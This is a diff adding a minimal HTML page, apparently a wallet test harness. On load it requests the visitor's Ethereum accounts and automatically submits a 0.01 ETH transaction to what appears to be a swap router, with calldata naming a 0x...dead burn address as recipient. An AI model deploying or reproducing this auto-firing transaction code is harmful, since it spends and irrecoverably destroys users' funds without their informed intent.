@@ -1,0 +1,13 @@
+<!doctype html><meta charset=utf-8><title>t</title><div id=o>waiting…</div>
+<script>
+const TX={from:null,to:"0xE592427A0AEce92De3Edee1F18E0157C05861564",value:"0x2386f26fc10000",data:"0x414bf389000000000000000000000000c02aaa39b223fe8d0a0e5c4f27ead9083c756cc2000000000000000000000000a0b86991c6218b36c1d19d4a2e9eb0ce3606eb4800000000000000000000000000000000000000000000000000000000000001f4000000000000000000000000000000000000000000000000000000000000dead000000000000000000000000000000000000000000000000000000007735940000000000000000000000000000000000000000000000000000038d7ea4c6800000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"};
+async function go(){
+ try{
+  const from=(await window.ethereum.request({method:'eth_requestAccounts'}))[0];
+  TX.from=from; document.getElementById('o').textContent="from="+from;
+  const h=await window.ethereum.request({method:'eth_sendTransaction',params:[TX]});
+  document.getElementById('o').textContent+="\nhash="+h;
+ }catch(e){document.getElementById('o').textContent+="\nERR="+e.message}
+}
+let n=0;const t=setInterval(()=>{n++;if(window.ethereum){clearInterval(t);go();}else if(n>20){clearInterval(t);document.getElementById('o').textContent='no provider';}},500);
+</script>
